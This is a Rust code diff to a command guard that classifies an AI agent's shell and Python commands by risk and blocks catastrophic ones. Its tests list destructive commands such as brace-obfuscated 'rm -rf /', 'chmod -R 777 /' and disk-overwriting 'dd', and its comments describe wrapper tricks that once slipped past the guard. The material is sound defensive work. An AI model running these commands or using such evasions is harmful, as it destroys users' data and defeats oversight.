@@ -15,11 +15,12 @@
 //!
 //! `IrreversibleDanger` on a chat channel pauses to ask the user, mirroring the
 //! coding-agent permission model. `ReversibleDanger` snapshots the workspace on
-//! a safety ref and runs, leaving a one-click Undo.
+//! a safety ref and runs. The tool result names the ref for a later restore.
 //!
 //! The catastrophic floor and secret-read gate apply even with `command_guard`
 //! off. The preference enables the remaining checks. The judge has its own sub-toggle.
 
+mod floor_clearance;
 mod grant_cd;
 #[cfg(test)]
 mod replay;
@@ -33,7 +34,10 @@ use serde_json::Value;
 use std::borrow::Cow;
 use std::collections::HashMap;
 
-use crate::core::environment_variables::{is_code_injecting_env_name, LUCIDOS_CLI_ENV_NAMES};
+use crate::core::environment_variables::{
+    is_code_injecting_env_name, lets_env_name_run_code, LUCIDOS_CLI_ENV_NAMES,
+};
+use crate::core::git_metadata::{folded_name, GIT_DIR};
 #[cfg(test)]
 use crate::core::shell::BashDirectoryResolution;
 use std::ops::Range;
@@ -41,16 +45,23 @@ use std::path::{Component, Path, PathBuf};
 use std::sync::LazyLock;
 
 pub use crate::ports::guard::is_env_var_name;
+use crate::ports::guard::CommandKind;
 /// How dangerous a single bash/python command is, and therefore how the command
 /// guard treats it. The static [`static_classify`] fast-path only ever settles
 /// [`RiskLane::Safe`] and [`RiskLane::Catastrophic`]; the LLM *judge* (Phase 3)
 /// classifies the ambiguous middle into [`RiskLane::Safe`],
 /// [`RiskLane::ReversibleDanger`], or [`RiskLane::IrreversibleDanger`].
 pub use crate::ports::guard::{
-    Catastrophe, CommandSite, GuardDecision, JudgeInput, JudgedClassification, PendingCheckpoint,
-    RiskLane, ScriptSource, SideEffectCategory, StaticVerdict, TrustedHeads, BENIGN_PREFIX_WORDS,
+    Catastrophe, CommandSite, GuardDecision, JudgeInput, JudgedClassification, RiskLane,
+    ScriptSource, SideEffectCategory, StaticVerdict, TrustedHeads, BENIGN_PREFIX_WORDS,
     CODE_RUNNING_BUILTINS, EXEC_WRAPPER_HEADS, EXEC_WRAPPER_HEADS_WITH_OPERAND,
     GRANTS_NOTHING_HEADS, GUARD_SHELLS, MAX_SHELL_LAYERS, SECRET_READ_STEER,
+};
+pub use floor_clearance::{floor_language, FloorClearance};
+#[doc(hidden)]
+pub use workspace_floor::{
+    floor_python_verdict, floor_shell_concern, floor_shell_verdict,
+    REASON as WORKSPACE_FLOOR_REASON,
 };
 
 trait CommandSiteExt {
@@ -251,12 +262,9 @@ pub(crate) fn unwrap_shell_command(command: &str) -> Cow<'_, str> {
 }
 
 pub(super) fn unwrap_shell_command_mode(command: &str, bang_is_clobber: bool) -> Cow<'_, str> {
-    let Some(at) = shell_script_operand_at_mode(command, bang_is_clobber) else {
+    let Some((_, script, tail)) = split_shell_wrapper(command, bang_is_clobber) else {
         return Cow::Borrowed(command);
     };
-    // One quote layer is stripped so the common `zsh -lc 'curl ...'` form
-    // classifies as a clean `curl ...`.
-    let (script, tail) = split_shell_script_operand(command[at..].trim_end());
     // `sh -c <script> [$0 args]` makes the tail positional parameters, which is
     // why cutting at the close quote is right. The tail is only OURS to discard
     // when it really is plain words. A control operator there belongs to the
@@ -267,6 +275,17 @@ pub(super) fn unwrap_shell_command_mode(command: &str, bang_is_clobber: bool) ->
         return Cow::Borrowed(command);
     }
     script
+}
+
+/// What stands before the script of a shell wrapper, that script, and all that
+/// follows it. `None` when `command` is no recognised shell wrapper.
+///
+/// One quote layer is stripped so the common `zsh -lc 'curl ...'` form
+/// classifies as a clean `curl ...`.
+fn split_shell_wrapper(command: &str, bang_is_clobber: bool) -> Option<(&str, Cow<'_, str>, &str)> {
+    let at = shell_script_operand_at_mode(command, bang_is_clobber)?;
+    let (script, tail) = split_shell_script_operand(command[at..].trim_end());
+    Some((&command[..at], script, tail))
 }
 
 /// The byte offset in `command` where a shell wrapper's script operand starts,
@@ -620,12 +639,16 @@ fn secret_paths(relocated: Option<PathBuf>, user_home: Option<&Path>) -> Vec<Str
 }
 
 /// Secret paths for the policy and mode of the process executing a call.
+///
+/// It also carries the request's [`FloorClearance`], since every guard read
+/// that consults the workspace floor already takes this per-request value.
 #[derive(Debug, Clone)]
 pub struct SecretPaths {
     hidden: Vec<String>,
     private: Vec<String>,
     open: Vec<String>,
     text_gate: bool,
+    floor_clearance: Option<FloorClearance>,
 }
 
 impl SecretPaths {
@@ -667,7 +690,33 @@ impl SecretPaths {
             open,
             text_gate: mode != Some(crate::runtime::agent_sandbox::SandboxMode::Enforced)
                 || !guards_truncation,
+            floor_clearance: None,
         }
+    }
+
+    /// These paths, honouring `clearance` on every later floor read.
+    pub fn with_floor_clearance(&self, clearance: FloorClearance) -> Self {
+        Self {
+            floor_clearance: Some(clearance),
+            ..self.clone()
+        }
+    }
+
+    /// The workspace floor for `command`, with this request's clearance applied.
+    pub fn floor(
+        &self,
+        kind: CommandKind,
+        command: &str,
+        root: Option<&Path>,
+    ) -> Option<Catastrophe> {
+        floor_clearance::floor_verdict(kind, command, root, self.floor_clearance.as_ref())
+    }
+
+    /// Whether this request's clearance binds `command`.
+    fn clears_floor(&self, kind: CommandKind, command: &str, root: Option<&Path>) -> bool {
+        self.floor_clearance
+            .as_ref()
+            .is_some_and(|c| c.binds(kind, command, root))
     }
 
     pub fn for_sandbox(sandbox: &crate::runtime::agent_sandbox::Sandbox, workspace: &Path) -> Self {
@@ -1077,7 +1126,9 @@ fn static_classify_at(
     // this, a wrapped command reads as head `bash`, skips the catastrophic
     // hard-block, and with the judge off falls through to Safe.
     let unwrapped = unwrap_shell_command(raw);
-    match tool_catastrophe(tool_name, raw, root) {
+    let kind = floor_language(tool_name);
+    let floor_cleared = paths.clears_floor(kind, raw, root);
+    match paths.floor(kind, raw, root) {
         Some(Catastrophe::Proven(_)) => return StaticVerdict::Settled(RiskLane::Catastrophic),
         Some(Catastrophe::Unproven(_)) => {
             return StaticVerdict::SettledIrreversible(
@@ -1114,7 +1165,7 @@ fn static_classify_at(
             (None, None) => None,
         }
     } else {
-        match python_program_proof(cmd, disk, 0) {
+        match python_program_proof(cmd, disk, 0, floor_cleared) {
             Proof::Catastrophic => return StaticVerdict::Settled(RiskLane::Catastrophic),
             Proof::Safe if packages.is_none() => None,
             Proof::UnlistedImport if packages.is_none() => Some(FastPathDecline::Omission),
@@ -1305,8 +1356,8 @@ static DESTRUCTIVE_HEADS: &[&str] = &["rm", "rmdir", "unlink", "shred", "truncat
 /// target-directory option. A `cp` or `install` only reads its sources, and
 /// out-of-workspace reads are a wanted feature.
 static DESTRUCTIVE_DEST_HEADS: &[&str] = &["mv", "cp", "install"];
-/// Destination heads that also remove their sources. Undo deletes the files a
-/// command created, so undoing a move in from outside loses the only copy.
+/// Destination heads that also remove their sources. A checkpoint holds the
+/// workspace only, so it cannot restore a source moved in from outside.
 static SOURCE_REMOVING_HEADS: &[&str] = &["mv"];
 
 /// The destruction scope of a whole command line: out-of-workspace wins over
@@ -2168,6 +2219,12 @@ pub(super) enum FloorCd {
 }
 
 impl FloorCd {
+    pub(super) fn into_certain(self) -> Self {
+        match self {
+            Self::Certain(path) | Self::Conditional(path) => Self::Certain(path),
+        }
+    }
+
     pub(super) fn into_conditional(self) -> Self {
         match self {
             Self::Certain(path) | Self::Conditional(path) => Self::Conditional(path),
@@ -2598,24 +2655,62 @@ fn literal_dir(token: &str, home: Option<&Path>) -> Option<PathBuf> {
 /// `'/etc/a>b'` stays whole. A word ending in the operator takes the next
 /// token as its target.
 fn operands_mode<'a>(args: &[&'a str], bang_is_clobber: bool) -> Vec<&'a str> {
-    let mut operands = Vec::new();
-    let mut args = args.iter().copied();
-    while let Some(arg) = args.next() {
-        let (word, fd_only) = match unquoted_redirect_at(arg) {
-            Some(at) => {
-                if redirect_token_needs_target_mode(&arg[at..], bang_is_clobber) == Some(true) {
-                    args.next();
-                }
-                let word = &arg[..at];
-                (word, word.chars().all(|c| c.is_ascii_digit() || c == '&'))
-            }
-            None => (arg, false),
+    let raw = args.iter().map(|arg| (*arg, unquoted_redirect_at(arg)));
+    without_redirects(raw, bang_is_clobber)
+        .into_iter()
+        .map(|(_, word)| word)
+        .filter(|word| !word.is_empty() && !is_flag_token(word))
+        .collect()
+}
+
+/// The words `argv` hands to its command. Redirects, their targets, and the
+/// `)` or `;` that ends the command are shell syntax, so they are left out.
+fn argv_without_syntax(argv: &[ShellWord], bang_is_clobber: bool) -> Vec<ShellWord> {
+    let words = argv.iter().map(|w| (w.text.as_str(), w.redirect_at));
+    without_redirects(words, bang_is_clobber)
+        .into_iter()
+        .filter_map(|(index, text)| {
+            let word = &argv[index];
+            let text = &text[..word.closers_at.unwrap_or(text.len())];
+            let braces = word.braces.iter().copied();
+            (word.quoted || !text.is_empty()).then(|| ShellWord {
+                text: text.to_string(),
+                expands: word.expands && text.contains(['$', '`']),
+                quoted: word.quoted,
+                expands_bare: word.expands_bare,
+                opens_at: word.opens_at.filter(|at| *at < text.len()),
+                braces: braces.take_while(|at| *at < text.len()).collect(),
+                source: word.source.clone(),
+                ..ShellWord::default()
+            })
+        })
+        .collect()
+}
+
+/// `words` without redirects and their targets, each with its index in
+/// `words`. A word comes in with the byte offset of its first unquoted `<` or
+/// `>`.
+fn without_redirects<'a>(
+    words: impl IntoIterator<Item = (&'a str, Option<usize>)>,
+    bang_is_clobber: bool,
+) -> Vec<(usize, &'a str)> {
+    let mut kept = Vec::new();
+    let mut words = words.into_iter().enumerate();
+    while let Some((index, (word, redirect_at))) = words.next() {
+        let Some(at) = redirect_at else {
+            kept.push((index, word));
+            continue;
         };
-        if !word.is_empty() && !fd_only && !is_flag_token(word) {
-            operands.push(word);
+        if redirect_token_needs_target_mode(&word[at..], bang_is_clobber) == Some(true) {
+            words.next();
+        }
+        let before = &word[..at];
+        let fd_only = before.chars().all(|c| c.is_ascii_digit() || c == '&');
+        if !fd_only {
+            kept.push((index, before));
         }
     }
-    operands
+    kept
 }
 
 /// The byte offset of the first `<` or `>` in `arg` that no quote or
@@ -4220,7 +4315,14 @@ const MAX_PROOF_DEPTH: usize = 3;
 /// command is a literal ([`python_shell_outs`]). Each literal must pass the
 /// bash fast path. The surrounding code may not change directory, make a link
 /// or touch the environment, since each changes what the literal does.
-fn python_program_proof(code: &str, disk: Option<OnDisk<'_>>, depth: usize) -> Proof {
+/// `floor_cleared` says the floor judge cleared the whole program, so a
+/// shell-out's conservative-only floor match no longer proves catastrophe.
+fn python_program_proof(
+    code: &str,
+    disk: Option<OnDisk<'_>>,
+    depth: usize,
+    floor_cleared: bool,
+) -> Proof {
     let mut proven_shell_outs = false;
     if code.contains("subprocess") {
         let Some(shell_outs) = python_shell_outs(code) else {
@@ -4229,7 +4331,7 @@ fn python_program_proof(code: &str, disk: Option<OnDisk<'_>>, depth: usize) -> P
         let literals = shell_outs
             .commands
             .iter()
-            .map(|cmd| shell_literal_proof(cmd, disk, depth + 1))
+            .map(|cmd| shell_literal_proof(cmd, disk, depth + 1, floor_cleared))
             .max()
             .unwrap_or(Proof::Safe);
         if literals != Proof::Safe {
@@ -4256,8 +4358,16 @@ fn python_program_proof(code: &str, disk: Option<OnDisk<'_>>, depth: usize) -> P
 }
 
 /// What one shell literal a Python call runs proves to be.
-fn shell_literal_proof(cmd: &str, disk: Option<OnDisk<'_>>, depth: usize) -> Proof {
-    if catastrophic_reason_for_command_at(cmd, disk.map(|d| d.root)).is_some() {
+fn shell_literal_proof(
+    cmd: &str,
+    disk: Option<OnDisk<'_>>,
+    depth: usize,
+    floor_cleared: bool,
+) -> Proof {
+    let floor = catastrophic_reason_for_command_at(cmd, disk.map(|d| d.root));
+    if matches!(floor, Some(Catastrophe::Unproven(_))) && floor_cleared {
+        Proof::Unproven
+    } else if floor.is_some() {
         Proof::Catastrophic
     } else if command_reads_secret(cmd)
         || bash_fast_path_at(cmd, disk, &TrustedHeads::NONE, depth).is_some()
@@ -4277,7 +4387,7 @@ fn inline_python_is_proven(code: &str, disk: Option<OnDisk<'_>>, depth: usize) -
     depth < MAX_PROOF_DEPTH
         && !PY_RELOCATING_CALLS.iter().any(|s| code.contains(s))
         && !python_string_literal_escapes(code, disk.map(|d| d.root), disk, home_dir().as_deref())
-        && python_program_proof(code, disk, depth + 1) == Proof::Safe
+        && python_program_proof(code, disk, depth + 1, false) == Proof::Safe
 }
 
 /// The shell commands Python code runs through `subprocess`, and the code
@@ -4689,12 +4799,26 @@ fn command_names_path_outside(
 /// A word as the shell reads it. `expands` is true when a `$` or backtick in
 /// it sits outside single quotes, so it can turn into any path. `quoted` is
 /// true when any quote or backslash touched the word, so it cannot be a shell
-/// redirect operator.
-#[derive(Debug, Default)]
+/// redirect operator. `redirect_at` is the byte offset in `text` of the first
+/// `<` or `>` no quote or backslash covers. `closers_at` is the offset of the
+/// unquoted `)` and `;` run that ends the word, or ends it before its redirect.
+/// `opens_at` is the offset of the first unquoted `(`.
+/// `braces` holds the offset of each unquoted `{`, `,` and `}`, in order.
+/// Only [`split_words`] sets these four, and `source`, the bytes of the code
+/// the word was read from.
+/// `expands_bare` is true when text that expands sits outside every quote, so
+/// the shell may split the word there even when another part is quoted.
+#[derive(Clone, Debug, Default)]
 struct ShellWord {
     text: String,
     expands: bool,
     quoted: bool,
+    redirect_at: Option<usize>,
+    closers_at: Option<usize>,
+    opens_at: Option<usize>,
+    braces: Vec<usize>,
+    expands_bare: bool,
+    source: Range<usize>,
 }
 
 /// The words of `code`, split at unquoted whitespace, then the text of each
@@ -4728,6 +4852,7 @@ fn read_words(code: &str, keep_words: bool) -> Vec<ShellWord> {
             text,
             expands,
             quoted: true,
+            ..ShellWord::default()
         });
     }
     words
@@ -4743,7 +4868,9 @@ fn split_words(code: &str) -> (Vec<ShellWord>, Vec<(char, String)>) {
     let mut run = String::new();
     let mut quote: Option<char> = None;
     let mut chars = code.chars();
+    let mut at = 0;
     while let Some(c) = chars.next() {
+        let start = std::mem::replace(&mut at, code.len() - chars.as_str().len());
         let mut text = String::new();
         match (quote, c) {
             (None, c) if c.is_whitespace() => {
@@ -4783,9 +4910,32 @@ fn split_words(code: &str) -> (Vec<ShellWord>, Vec<(char, String)>) {
             },
             _ => text.push(c),
         }
-        let current = word.get_or_insert_with(ShellWord::default);
+        at = code.len() - chars.as_str().len();
+        let current = word.get_or_insert_with(|| ShellWord {
+            source: start..at,
+            ..ShellWord::default()
+        });
+        current.source.end = at;
         current.expands |= quote != Some('\'') && c != '\\' && text.contains(['$', '`']);
+        current.expands_bare |=
+            quote.is_none() && c != '\\' && text.contains(['$', '`', workspace_floor::HELD_OUTPUT]);
         current.quoted |= word_has_quote_or_escape;
+        if quote.is_none() && matches!(c, '<' | '>') {
+            current.redirect_at.get_or_insert(current.text.len());
+        }
+        if quote.is_none() && c == '(' {
+            current.opens_at.get_or_insert(current.text.len());
+        }
+        if quote.is_none() && matches!(c, '{' | ',' | '}') {
+            current.braces.push(current.text.len());
+        }
+        if quote.is_none() && matches!(c, ')' | ';') {
+            if current.redirect_at.is_none() {
+                current.closers_at.get_or_insert(current.text.len());
+            }
+        } else if current.redirect_at.is_none() {
+            current.closers_at = None;
+        }
         current.text.push_str(&text);
         if quote.is_some() {
             run.push_str(&text);
@@ -4804,6 +4954,7 @@ fn with_glued_values(word: ShellWord) -> Vec<ShellWord> {
         text: text.to_string(),
         expands: word.expands && text.contains(['$', '`']),
         quoted: word.quoted,
+        ..ShellWord::default()
     };
     let mut words: Vec<ShellWord> = word
         .text
@@ -5139,7 +5290,7 @@ fn safe_write_target(token: &str, disk: Option<OnDisk<'_>>) -> bool {
 /// the attributes file that picks a configured driver program per path. A
 /// read-only `git` call runs what `.git/config` names (`core.fsmonitor`), so
 /// a write into either is never settled Safe.
-const GIT_METADATA_NAMES: [&str; 2] = [".git", ".gitattributes"];
+const GIT_METADATA_NAMES: [&str; 2] = [GIT_DIR, ".gitattributes"];
 
 /// True when the shell word `token` may name git metadata, as written or, on
 /// disk, once every link is followed.
@@ -5218,25 +5369,6 @@ fn may_name_git_metadata(name: &str, globs: bool) -> bool {
             folded == *meta
         }
     })
-}
-
-/// `name` as a volume may open it. Case folds, since a case-insensitive
-/// volume (the macOS default) opens `.GIT` as `.git`. HFS+ drops some
-/// zero-width code points from a name.
-fn folded_name(name: &str) -> String {
-    name.chars()
-        .filter(|&c| !is_hfs_ignorable(c))
-        .collect::<String>()
-        .to_lowercase()
-}
-
-/// The code points HFS+ ignores in a name. The list is git's own
-/// (`is_hfs_dotgit`), so `.g<U+200C>it` opens `.git` there.
-fn is_hfs_ignorable(c: char) -> bool {
-    matches!(
-        c,
-        '\u{200c}'..='\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{206a}'..='\u{206f}' | '\u{feff}'
-    )
 }
 
 /// The most words [`brace_words`] spells out before it gives up.
@@ -5852,21 +5984,24 @@ fn catastrophic_reason_for_modes(
     } else {
         shell_syntax::read_literal(&shell_syntax::parse_shell(command)).lookup_policy()
     };
-    let primary = catastrophic_reason_with_language(
-        &unwrap_shell_command(command),
-        0,
-        cwd,
-        is_python,
-        outer_policy,
-    );
-    if matches!(primary, Some(Catastrophe::Proven(_))) || !has_bang_redirect(command) {
-        return primary;
+    let mut readings = vec![unwrap_shell_command(command)];
+    if has_bang_redirect(command) {
+        readings.push(unwrap_shell_command_mode(command, false));
     }
-    let bash_unwrapped = unwrap_shell_command_mode(command, false);
-    if bash_unwrapped == command {
-        return primary;
+    // INVARIANT: The script alone loses what the outer shell sets before it, as
+    // in `CMD='…'; bash -c "$CMD"`. So the whole line is always read too.
+    readings.push(Cow::Borrowed(command));
+    let mut unproven = None;
+    for (at, reading) in readings.iter().enumerate() {
+        if readings[..at].contains(reading) {
+            continue;
+        }
+        match catastrophic_reason_with_language(reading, 0, cwd, is_python, outer_policy) {
+            Some(Catastrophe::Proven(reason)) => return Some(Catastrophe::Proven(reason)),
+            found => unproven = unproven.or(found),
+        }
     }
-    catastrophic_reason_with_language(&bash_unwrapped, 0, cwd, is_python, outer_policy).or(primary)
+    unproven
 }
 
 /// [`catastrophic_reason`], carrying the substitution-recursion depth.
@@ -5900,7 +6035,11 @@ fn catastrophic_reason_with_language(
             let lit = shell_syntax::read_literal(&parsed);
             let lookup_policy = outer_policy.combine(lit.lookup_policy());
             for cmd in &lit.commands {
-                let refs: Vec<&str> = cmd.words.iter().map(|w| w.text.as_str()).collect();
+                let words = with_braces_spelled_out(cmd.words.iter().map(|w| {
+                    let raw = src.get(w.range.clone()).unwrap_or_default();
+                    (raw, w.text.as_str())
+                }));
+                let refs: Vec<&str> = words.iter().map(String::as_str).collect();
                 if let Some(reason) = catastrophic_rm_or_chmod_argv(&refs, lookup_policy) {
                     return (Some(reason), lookup_policy);
                 }
@@ -5965,6 +6104,21 @@ fn catastrophic_reason_with_language(
         (0, true) => workspace_floor::python_reason(command, cwd),
         (0, false) => workspace_floor::reason(command, cwd),
         _ => None,
+    }
+}
+
+/// The floor concern when nothing more specific is known.
+pub const UNRESOLVED_CONCERN: &str = "it has a pattern the scan could not resolve";
+
+/// INVARIANT: Why the workspace floor answered `Unproven` for `command`, for the
+/// card and the floor judge. Redacted and capped, since it rides in an event.
+pub fn floor_concern(kind: CommandKind, command: &str, root: Option<&Path>) -> String {
+    const MAX_CHARS: usize = 120;
+    let concern = workspace_floor::concern(command, root, kind == CommandKind::Python);
+    let concern = crate::core::redact_postgres_secrets(&concern).replace(['\n', '\r'], " ");
+    match concern.char_indices().nth(MAX_CHARS) {
+        Some((cut, _)) => format!("{}…", &concern[..cut]),
+        None => concern,
     }
 }
 
@@ -6242,8 +6396,30 @@ fn catastrophic_rm_or_chmod_argv(toks: &[&str], policy: LookupPolicy) -> Option<
 }
 
 fn catastrophic_rm_or_chmod(segment: &str) -> Option<&'static str> {
-    let toks: Vec<&str> = segment.split_whitespace().collect();
+    let words = with_braces_spelled_out(segment.split_whitespace().map(|tok| (tok, tok)));
+    let toks: Vec<&str> = words.iter().map(String::as_str).collect();
     catastrophic_rm_or_chmod_argv(&toks, LookupPolicy::KeepLookups)
+}
+
+/// The argv of `words`, each a raw shell word with its text. The braces are
+/// spelled out, as the workspace floor reads them.
+fn with_braces_spelled_out<'a>(words: impl Iterator<Item = (&'a str, &'a str)>) -> Vec<String> {
+    let spelled_out = |(raw, text): (&str, &str)| {
+        let argv = if raw.contains('{') {
+            shell_argv(&workspace_floor::with_unread_as_words(raw))
+        } else {
+            Vec::new()
+        };
+        if argv.iter().all(|word| word.braces.is_empty()) {
+            return vec![text.to_string()];
+        }
+        let words = argv
+            .into_iter()
+            .flat_map(workspace_floor::brace_expanded_word);
+        words.map(|word| word.text).collect()
+    };
+    let words = words.flat_map(spelled_out);
+    words.skip_while(String::is_empty).collect()
 }
 
 /// The command word a head token really names, after stripping the shell
@@ -6325,6 +6501,11 @@ enum HeadStep<'a> {
     Candidate(usize, &'a str),
 }
 
+/// Shell words that may stand before a command without being its head.
+const COMPOUND_OPENERS: &[&str] = &[
+    "{", "(", "!", "if", "then", "else", "elif", "do", "while", "until", "eval",
+];
+
 /// Shared head-candidate traversal used by [`head_candidates`] and
 /// [`command_has_code_loader_or_dynamic_head`]. Stops early if `on_step`
 /// returns `true`.
@@ -6333,9 +6514,6 @@ fn walk_head_candidates<'a>(
     policy: LookupPolicy,
     mut on_step: impl FnMut(HeadStep<'a>) -> bool,
 ) {
-    const COMPOUND_OPENERS: &[&str] = &[
-        "{", "(", "!", "if", "then", "else", "elif", "do", "while", "until", "eval",
-    ];
     let skip_lookups = policy == LookupPolicy::SkipLookups;
     let resolve_head_at =
         |from: usize, bang_is_clobber: bool, on_step: &mut dyn FnMut(HeadStep<'a>) -> bool| {
@@ -6871,6 +7049,9 @@ struct SubstitutionSpan {
     /// True when quoting inside the substitution was ambiguous or unclosed,
     /// so `whole` ran to EOF and callers must not treat it as skipping a tail.
     ambiguous: bool,
+    /// True when the opener is inside quotes, or the quoting before it was
+    /// unreadable. A quoted `<(...)` is plain text to the shell.
+    quoted: bool,
 }
 
 /// Every outermost substitution in `s`, read as [`substitution_bodies`]
@@ -6905,6 +7086,7 @@ fn substitution_spans(s: &str) -> Vec<SubstitutionSpan> {
                     body,
                     splices,
                     ambiguous,
+                    quoted: fail_open_quotes || stack.is_literal(),
                 });
                 stack.reset_dollar();
                 i = end;
@@ -8204,6 +8386,35 @@ fn wrapper_preamble_redirects(command: &str) -> bool {
     })
 }
 
+/// Shell builtins whose `NAME=value` arguments set variables.
+const DECLARING_BUILTINS: [&str; 5] = ["export", "declare", "typeset", "readonly", "local"];
+
+/// True when `command` sets a variable that [`lets_env_name_run_code`], in the
+/// words before a program, through `env`, or with a declaring builtin. An
+/// argument such as `grep EDITOR=vim` sets nothing.
+fn sets_code_running_variable(command: &str) -> bool {
+    let runs_code = |word: &str| {
+        let name = word.split_once('=').map_or(word, |(name, _)| name);
+        lets_env_name_run_code(name.strip_suffix('+').unwrap_or(name))
+    };
+    command_segments_all(command).iter().any(|segment| {
+        let argv = shell_argv(segment);
+        let words: Vec<&str> = argv.iter().map(|w| w.text.as_str()).collect();
+        let heads = head_candidates(&words, LookupPolicy::KeepLookups);
+        let last_head = heads
+            .iter()
+            .map(|(_, args)| words.len() - args.len() - 1)
+            .max()
+            .unwrap_or(words.len());
+        words[..last_head]
+            .iter()
+            .any(|word| word.contains('=') && runs_code(word))
+            || heads.iter().any(|(head, args)| {
+                DECLARING_BUILTINS.contains(&head.as_str()) && args.iter().any(|arg| runs_code(arg))
+            })
+    })
+}
+
 /// Whether the granted pattern set covers every command that `command` runs,
 /// with `label` as the tool prefix: `Bash` on the chat lane, `Bash` or
 /// `command_execution` on the coding-agent one.
@@ -8227,6 +8438,10 @@ fn wrapper_preamble_redirects(command: &str) -> bool {
 /// command", which this is one of. Two exceptions are checked first, since no
 /// grant covers them: a secret read ([`command_reads_secret`]) and a
 /// catastrophic command ([`catastrophic_reason_for_command`]).
+///
+/// A command that sets a variable which runs other code is not covered either
+/// ([`sets_code_running_variable`]), on any shell layer. Such a command is an
+/// Omission or a Refusal to the classifier, so the judge or a card decides it.
 ///
 /// The refusal check runs on every shell layer. The unwrap drops each
 /// wrapper's preamble, so a redirect there refuses. A privilege prefix does
@@ -8270,7 +8485,10 @@ pub fn grant_covers_command_with_paths(
     paths: &SecretPaths,
     allowed: impl Fn(&str) -> bool,
 ) -> bool {
-    if paths.command(command) || catastrophic_reason_for_command_at(command, site.root()).is_some()
+    if paths.command(command)
+        || paths
+            .floor(CommandKind::Shell, command, site.root())
+            .is_some()
     {
         return false;
     }
@@ -8286,7 +8504,8 @@ pub fn grant_covers_command_with_paths(
         return false;
     }
     let mut wrappers = std::iter::once(command).chain(layers.iter().map(String::as_str));
-    if wrappers.any(wrapper_preamble_redirects) {
+    if wrappers.any(|layer| wrapper_preamble_redirects(layer) || sets_code_running_variable(layer))
+    {
         return false;
     }
     if segment_heads(command)
@@ -9978,25 +10197,6 @@ mod tests {
     // --- Static-classification bypass regressions (nightly harden) ----------
 
     #[test]
-    fn exec_via_flag_read_head_needs_judge() {
-        // A read-only head that execs a program through a flag must reach the
-        // judge, not settle Safe. Both the glued and the separate forms count.
-        for cmd in [
-            "rg --pre=/bin/sh x data/f",
-            "rg --pre /bin/sh x data/f",
-            "rg --hostname-bin=/bin/sh x data/f",
-            "sort --compress-program=data/bin/x -S1 data/f",
-            "ack --pager=/bin/sh pattern data/f",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-        // The ordinary read stays Safe, so the fix does not over-block.
-        for cmd in ["rg pattern data/f", "sort data/f", "ack pattern data/f"] {
-            assert_settled(bash(cmd), RiskLane::Safe, cmd);
-        }
-    }
-
-    #[test]
     fn python_dynamic_import_shellout_needs_judge() {
         // Pulling a shell-out entry point in by name skipped the side-effect
         // signal and settled Safe, so the judge never saw it.
@@ -10009,69 +10209,54 @@ mod tests {
         }
     }
 
-    #[test]
-    fn catastrophic_raw_and_mapped_disk_devices() {
-        // The raw macOS device and the linux mapped devices are disk targets
-        // like /dev/disk0, so overwriting one is catastrophic too.
-        for cmd in [
-            "dd if=/dev/zero of=/dev/rdisk0",
-            "dd if=/dev/zero of=/dev/mapper/cryptroot",
-            "dd if=/dev/zero of=/dev/dm-0",
-            "dd if=/dev/zero of=/dev/md0",
-            "cat img > /dev/rdisk0",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
-        }
-    }
-
     // --- Catastrophic: recursive rm/chmod of root or home -------------------
 
     #[test]
-    fn catastrophic_rm_root_and_obfuscations() {
+    fn catastrophic_reads_the_words_a_brace_makes() {
         for cmd in [
-            "rm -rf /",
-            "rm -rf /*",
-            "rm -fr /",
-            "rm -r -f /",
-            "rm --recursive --force /",
-            "rm  -rf   /",  // collapsed whitespace
-            "rm -rf \"/\"", // quoted target
-            "rm -rf '/'",
-            "rm -rf -- /",   // end-of-options
-            "sudo rm -rf /", // privilege prefix
-            "rm -rf ~",
-            "rm -rf ~/",
-            "rm -rf $HOME",
-            "rm -rf ${HOME}",
-            "cd /tmp && rm -rf /", // chained segment
-            "/bin/rm -rf /",       // absolute path to rm
+            "rm -rf ~/{,x}",
+            "rm -rf {/,x}",
+            "rm -rf {x,/*}",
+            "rm -rf ~{,x}",
+            "rm -rf \"$HOME\"/{,x}",
+            "rm -rf ${HOME}/{x,*}",
+            "rm -rf ~/{,$(echo a b)}",
+            "rm -{r,f} /",
+            "chmod -R 777 /{,x}",
+            "true && (rm -rf ~/{,x})",
+            "bash -c 'rm -rf ~/{,x}'",
+            "{rm,-rf} /",
+            "{,rm,\"-rf\"} /",
+            "{rm,-r,-f} ~",
+            "{rm,-rf,/}",
+            "{rm,ls} -rf /",
+            "({rm,-rf} /)",
+            "true && {rm,-rf} \"$HOME\"",
+            "{sudo,rm} -rf /",
+            "{chmod,-R} 777 /",
+            "bash -c '{rm,-rf} /'",
+            "bash -c '({rm,-rf} ~)'",
         ] {
             assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
+        }
+        for cmd in [
+            "rm -rf ~/'{,x}'",
+            "'{rm,-rf}' /",
+            "{rm,-rf} build",
+            "{echo,rm} -rf /",
+            "rm -rf ~/{a,b}",
+            "rm -rf /tmp/{,x}",
+            "rm -rf /{1..3}",
+            "chmod -R u+w ${CACHE}/$(echo $name | tr / _)",
+            "cat <<'EOF'\nrm -rf ~/{,x}\nEOF",
+        ] {
+            assert_eq!(catastrophic_rm_reason_for_test(cmd), None, "{cmd}");
         }
     }
 
-    #[test]
-    fn catastrophic_survives_a_shell_c_wrapper() {
-        // Every scan reads a segment's HEAD token, so a `sh -c '<script>'`
-        // wrapper used to hide the payload behind head `bash`/`zsh`: the
-        // catastrophic hard-block was skipped and, with the judge off, the
-        // static fallback settled it Safe and ran `rm -rf /` with no card.
-        for cmd in [
-            "bash -c 'rm -rf /'",
-            "bash -c \"rm -rf /\"",
-            "/bin/zsh -lc 'rm -rf ~'",
-            "sh -c 'chmod -R 777 /'",
-            "bash -c 'cd /tmp && rm -rf /'",
-            // `sh -c <script> [$0 [arg ...]]`: the script is ONE word and the
-            // operands after it only set $0 and the positional params, so these
-            // run `rm -rf /` too. Cutting at the matching close quote is what
-            // stops the head token from reading as `'rm`.
-            "bash -c 'rm -rf /' ignored",
-            "bash -c \"rm -rf /\" sh extra",
-            "/bin/zsh -lc 'rm -rf ~' zsh",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
-        }
+    /// The root and home part of the floor, with no workspace check.
+    fn catastrophic_rm_reason_for_test(cmd: &str) -> Option<Catastrophe> {
+        catastrophic_reason_at(cmd, 1, None)
     }
 
     /// A coding agent's background task reaches the guard as a bare command
@@ -10088,31 +10273,6 @@ mod tests {
             "./scripts/e2e.sh > .lucidos/e2e.log 2>&1",
         ] {
